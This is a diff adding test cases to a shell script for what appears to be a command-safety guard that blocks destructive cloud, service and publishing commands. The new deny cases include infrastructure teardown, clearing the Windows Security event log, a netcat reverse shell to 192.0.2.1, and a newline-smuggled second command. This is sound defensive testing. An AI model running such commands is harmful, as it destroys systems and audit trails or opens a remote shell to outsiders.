@@ -223,6 +223,28 @@ run_case 'robocopy C:\tmp\empty D:\data /MIR' deny
 run_case 'rsync -a --delete /tmp/empty/ /data/' deny
 run_case 'robocopy C:\src D:\dst' allow
 run_case 'rsync -a /tmp/src/ /data/' allow
+# 2026-12-05：云与 IaC（判据意图参照 cc-safety-net rulebooks；只读形态放行）
+run_case 'terraform destroy' deny
+run_case 'aws s3 rb s3://bucket --force' deny
+run_case 'gcloud projects delete p --quiet' deny
+run_case 'az group delete -n rg --yes' deny
+run_case 'terraform plan' allow
+run_case 'aws s3 ls' allow
+# 2026-12-05：系统服务 / 取证 / 进程 / 发布 / 取回执行
+run_case 'sc delete MyService' deny
+run_case 'systemctl disable nginx' deny
+run_case 'wevtutil cl Security' deny
+run_case 'killall -9 node' deny
+run_case 'npm publish' deny
+run_case 'nc -e cmd.exe 192.0.2.1 4444' deny
+run_case 'sc query MyService' allow
+run_case 'systemctl status nginx' allow
+run_case 'wevtutil qe Security /c:1' allow
+run_case 'npm view react version' allow
+run_case 'npm publish --dry-run' allow
+run_case 'cargo publish --dry-run' allow
+run_case 'echo hi
+sc delete MyService' deny
 run_case "python $TMPD/safe.py" allow
 run_case "python $TMPD/ok.py" allow
 run_case 'rg "SHFileOperation" docs/' allow
